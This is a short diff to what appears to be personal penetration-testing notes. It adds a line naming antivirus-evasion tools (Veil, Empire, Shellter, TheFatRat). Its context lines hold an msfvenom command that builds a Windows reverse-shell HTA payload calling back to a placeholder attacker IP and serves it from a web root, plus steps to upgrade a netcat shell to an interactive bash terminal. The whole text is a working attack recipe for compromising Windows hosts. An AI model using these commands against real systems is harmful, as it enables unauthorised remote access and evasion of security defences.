@@ -7,6 +7,8 @@ nikto
 
 execute attack site > .hta
 
+passanti > veil, empire, shellter, the fat rat
+
 payload > sudo msfvenom -p windows/shell_reverse_tcp LHOST=<attacker-ip> LPORT=<attacker-listener-port> -f hta-psh -o /var/www/html/file.hta
 
 after nc shell > python -c 'import pty; pty.spawn("/bin/bash")' > ctr + z > stty row -echo > fg
